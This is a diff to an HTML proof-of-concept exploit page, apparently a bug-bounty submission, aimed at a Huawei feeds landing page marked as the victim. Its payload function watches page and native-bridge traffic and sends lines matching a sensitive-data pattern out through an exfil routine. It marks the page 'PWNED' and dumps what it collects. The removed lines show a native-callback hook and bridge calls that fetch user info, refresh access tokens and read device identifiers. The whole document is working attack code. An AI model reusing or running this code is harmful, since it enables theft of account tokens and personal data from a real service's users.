@@ -3,6 +3,7 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="referrer" content="no-referrer">
 <title>加载中…</title>
 <link rel="preconnect" href="https://feeds-drcn.cloud.huawei.com.cn">
 
@@ -13,7 +14,7 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 </style>
 </head>
 <body>
-<div id="ver">POC v4.10 单页零click</div>
+<div id="ver">POC v4.11 单页零click</div>
 <div id="st">初始化…</div>
 <!-- v4.10：不预取victim响应（iframe预热会以匿名上下文缓存SSR响应，
 导致主导航复用无登录态版本=hasLoggedOn=0+工具栏消失）；仅preconnect暖连接 -->
@@ -38,7 +39,7 @@ var TARGET = 'https://feeds-drcn.cloud.huawei.com.cn/landingpage/latest?docid=10
 function WIN_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v4.10' + ' ' + location.href };
+  var R = { proof: 'P3@' + 'v4.11' + ' ' + location.href };
   try {
     var prev = localStorage.getItem('p3r');
     if (prev) { R.prev = prev.substring(0, 150); }
@@ -78,33 +79,21 @@ function WIN_PAYLOAD() {
       if (s.length > 60 && JUICY.test(s) && !window.__P3_X) {
         window.__P3_X = 1;
         exfil('x_' + id, line);
-        try { alert('[H-016 P3-EXFIL v4.10] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v4.11] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
       } else {
         R['spy_' + id] = line;
       }
     } catch (e4) { }
   }
   document.title = 'P3-PWNED@' + location.host;
-  try {
-    if (window.hwbr && typeof window.hwbr.callbackFromNative === 'function') {
-      var orig = window.hwbr.callbackFromNative;
-      window.hwbr.callbackFromNative = function (id, ok, code, content, keep) {
-        snif(id, ok, code, content);
-        try { return orig.apply(this, arguments); } catch (e5) { }
-      };
-    } else {
-      window.hwbr = window.hwbr || {};
-      window.hwbr.callbackFromNative = function (id, ok, code, content) {
-        snif(id, ok, code, content);
-      };
-    }
-  } catch (e3) { R.spy = 'hwbr protected, skip'; }
+  /* v4.11：禁用hwbr回调hook与自发invoke（v4.7-4.10实测竞态页工具栏消失，
+   * 嫌疑=stub吞掉SDK回调污染页面初始化；本版只做纯被动观察） */
   function juicyCheck(tag, line) {
     try {
       var s = String(line || '');
       if (s.length > 40 && JUICY.test(s)) {
         exfil('x_' + tag, s);
-        try { alert('[H-016 P3-EXFIL v4.10] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v4.11] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
       } else {
         R[tag] = s.substring(0, 500);
       }
@@ -168,12 +157,6 @@ function WIN_PAYLOAD() {
     try { window._hwbrNative.invoke(svc, act, id, JSON.stringify(args), -1); }
     catch (e) { R[id] = 'ERR ' + e; }
   }
-  call('ui', 'account', 'getUserInfo', []);
-  call('rat', 'account', 'refreshAT', []);
-  call('oaid', 'browser', 'getOaid', []);
-  call('ph', 'browser', 'getPublicHttpHeader', [false]);
-  call('ci', 'browser', 'getClientInfo', []);
-  call('pl', 'app', 'getPluginList', []);
   try {
     R.hwbrowser_str = JSON.stringify(window.hwbrowser).substring(0, 800);
   } catch (e6) {
@@ -225,7 +208,7 @@ function WIN_PAYLOAD() {
       document.write('<!DOCTYPE html><html><head><meta charset="utf-8"><title>P3-DUMP</title>' +
         '<style>body{background:#111;color:#0f0;font:12px/1.6 monospace;padding:10px;word-break:break-all;white-space:pre-wrap}' +
         '#h{color:#ff0;font-weight:bold;font-size:14px;margin-bottom:8px}</style></head><body>' +
-        '<div id="h">[H-016 P3-DUMP v4.10] ' + location.href + '</div>' + safe + '</body></html>');
+        '<div id="h">[H-016 P3-DUMP v4.11] ' + location.href + '</div>' + safe + '</body></html>');
       document.close();
     } catch (e) { }
   }
